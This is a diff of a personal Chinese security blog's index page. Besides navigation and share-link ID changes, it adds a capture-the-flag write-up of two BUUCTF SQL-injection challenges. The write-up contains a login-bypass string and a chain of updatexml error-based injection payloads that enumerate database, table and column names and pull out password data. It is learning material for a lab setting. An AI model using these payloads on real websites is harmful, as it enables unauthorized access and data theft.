@@ -59,6 +59,8 @@
         
           <a class="main-nav-link" href="/archives">Archives</a>
         
+          <a class="main-nav-link" href="/topics/">专题</a>
+        
       </nav>
       <nav id="sub-nav">
         
@@ -224,7 +226,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/14/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" data-id="cmy8so1sa000y1wth9sj93ocv" data-title="文件上传" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/14/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" data-id="cmya1vdvw00114cth0ucagvnp" data-title="文件上传" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -302,11 +304,33 @@
 <p>所以</p>
 <p><img src="https://toast145145.github.io/images/image-20261213120644227.png" alt="image-20261213120644227"></p>
 <p>#记得将前面的admin改为不可执行的，就出答案了</p>
+<h1 id="五-极客大挑战-2019-EasySQL"><a href="#五-极客大挑战-2019-EasySQL" class="headerlink" title="五.[极客大挑战 2019]EasySQL"></a>五.[极客大挑战 2019]EasySQL</h1><p>先输出admin，admin。F12打开harkbor,先看注入点：一般来说是username后面，但是如果要查找，先在两个后面分别加上‘，看报错，再选择正确的闭合符加上#，结果就是是注入点的会有不一样的显现。<img src="C:\Users\Toast\AppData\Roaming\Typora\typora-user-images\image-20261230162617910.png" alt="image-20261230162617910"></p>
+<p>1.看闭合符</p>
+<p>打单引号，发现<img src="C:\Users\Toast\AppData\Roaming\Typora\typora-user-images\image-20261230162958170.png" alt="image-20261230162958170"></p>
+<p>得知就是单引号，直接用万能密码admin’ or 1&#x3D;1#</p>
+<p><strong>注意</strong>1.在做这题的时候，我是用admin’ or ‘1’&#x3D;’1#,这样是不对的，因为这个#和前面的1组成的字符串。使#失效</p>
+<p>​		2.对于这个#键，一般是在hackbor上将其url编码，不然在url上就当成了截断点，后面就传不到服务器。</p>
+<h1 id="六-极客大挑战-2019-HardSQL"><a href="#六-极客大挑战-2019-HardSQL" class="headerlink" title="六.[极客大挑战 2019]HardSQL"></a>六.[极客大挑战 2019]HardSQL</h1><p>先看是字符型还是数字型，<img src="C:\Users\Toast\AppData\Roaming\Typora\typora-user-images\image-20261230174919055.png" alt="image-20261230174919055"></p>
+<p>发现是存在过滤。使用字典爆破。<img src="C:\Users\Toast\AppData\Roaming\Typora\typora-user-images\image-20261230175142693.png" alt="image-20261230175142693"></p>
+<p>看其长度，不是777就是被过滤了，由此可见报错注入是没有过滤，对于空格，and有过滤，但是没有or的。再加上网页有报错提醒，可以判断是报错注入（通过1’ or 1#进入页面发现没有回显，所以union注入不行）</p>
+<p>有知识点就是&#x3D;可以用like来避免过滤。</p>
+<p>所以1’or(updatexml(1,concat(0x7e,database()),1),1)#</p>
+<p>爆库geek</p>
+<p>所以1’or(updatexml(1,concat(0x7e,(select(group_concat(table_name))from(information_schema.tables)where(table_schema)like”geek”)),1),1)</p>
+<p>爆表~H4rDsq1</p>
+<p>所以1’or(updatexml(1,concat(0x7e,(select(group_concat(column_name))from(information_schema.columns)where(table_name)like”H4rDsq1”)),1),1)#</p>
+<p>爆列~id,username,password</p>
+<p>所以1’or(updatexml(1,concat(0x7e,(select(group_concat(password))from(H4rDsq1)),1),1))#拿到前面后面还没显示。</p>
+<p>再1’or(updatexml(1,concat(0x7e,(select(group_concat((right(password,25))))from(H4rDsq1)),1),1))#</p>
+<p>b2098c4a5c} 拼接</p>
+<p>得到flag</p>
+<h1 id="—————————总结——————————"><a href="#—————————总结——————————" class="headerlink" title="—————————总结——————————"></a>—————————总结——————————</h1><p>1.就是万能密码是可以用1’ or 1#就可以，因为1就是true。</p>
+<p>2.对于过滤的词，可以是用字典来爆破。</p>
 
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/12/BUUCTF%E4%B8%AD%E7%9A%84web/" data-id="cmy8so1s300021wth930h8i32" data-title="BUUCTF中的web" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/12/BUUCTF%E4%B8%AD%E7%9A%84web/" data-id="cmya1vdv600024cth1b293i9o" data-title="BUUCTF中的web" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -358,7 +382,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/12/SQL%E7%9A%84%E4%BA%8C%E6%AC%A1%E6%B3%A8%E5%85%A5/" data-id="cmy8so1s6000k1wthh6nn0yom" data-title="SQL的二次注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/12/SQL%E7%9A%84%E4%BA%8C%E6%AC%A1%E6%B3%A8%E5%85%A5/" data-id="cmya1vdvf000e4cthda998oyq" data-title="SQL的二次注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -405,7 +429,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/12/sql%E9%A2%98%E7%9B%AE/" data-id="cmy8so1sa000z1wth85c3ax01" data-title="sql题目" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/12/sql%E9%A2%98%E7%9B%AE/" data-id="cmya1vdvv000z4cthhcen0r37" data-title="sql题目" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -458,7 +482,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/10/SQL%E7%9A%84%E7%A9%BA%E6%A0%BC%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/" data-id="cmy8so1s6000h1wthgr8j6gi4" data-title="SQL的空格过滤绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/10/SQL%E7%9A%84%E7%A9%BA%E6%A0%BC%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/" data-id="cmya1vdvi000k4cth12zt6xbr" data-title="SQL的空格过滤绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -503,7 +527,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/10/SQL%E7%9A%84and%E5%92%8Cor%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/" data-id="cmy8so1s5000b1wth1rd65bl3" data-title="SQL的and和or过滤绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/10/SQL%E7%9A%84and%E5%92%8Cor%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/" data-id="cmya1vdve000c4cth546t7p63" data-title="SQL的and和or过滤绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -560,7 +584,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E6%B3%A8%E5%85%A5%E8%BF%87%E6%BB%A4%E6%B3%A8%E9%87%8A%E7%AC%A6%E7%BB%95%E8%BF%87/" data-id="cmy8so1s300031wth070y8p8a" data-title="SQL注入过滤注释符绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E6%B3%A8%E5%85%A5%E8%BF%87%E6%BB%A4%E6%B3%A8%E9%87%8A%E7%AC%A6%E7%BB%95%E8%BF%87/" data-id="cmya1vdva00064cthclvnan85" data-title="SQL注入过滤注释符绕过" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -613,7 +637,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E7%9A%84cookie%E6%B3%A8%E5%85%A5/" data-id="cmy8so1s5000e1wth1qq911z4" data-title="SQL的HTTPcookie注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E7%9A%84cookie%E6%B3%A8%E5%85%A5/" data-id="cmya1vdvf000d4cthhbk1158c" data-title="SQL的HTTPcookie注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -658,7 +682,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E7%9A%84HTTP%E5%A4%B4referer/" data-id="cmy8so1s400061wth2j3k8pqj" data-title="SQL的HTTP头referer" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/09/SQL%E7%9A%84HTTP%E5%A4%B4referer/" data-id="cmya1vdvb00084cthhkdtclxc" data-title="SQL的HTTP头referer" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -709,7 +733,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/08/SQL%E7%9A%84HTTP%E5%A4%B4uagent%E6%B3%A8%E5%85%A5/" data-id="cmy8so1s400071wth39qdhau8" data-title="SQL的HTTP头uagent注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/08/SQL%E7%9A%84HTTP%E5%A4%B4uagent%E6%B3%A8%E5%85%A5/" data-id="cmya1vdvc00094cthbl5h3qaz" data-title="SQL的HTTP头uagent注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -815,6 +839,8 @@
     <a href="/" class="mobile-nav-link">Home</a>
   
     <a href="/archives" class="mobile-nav-link">Archives</a>
+  
+    <a href="/topics/" class="mobile-nav-link">专题</a>
   
 </nav>
     
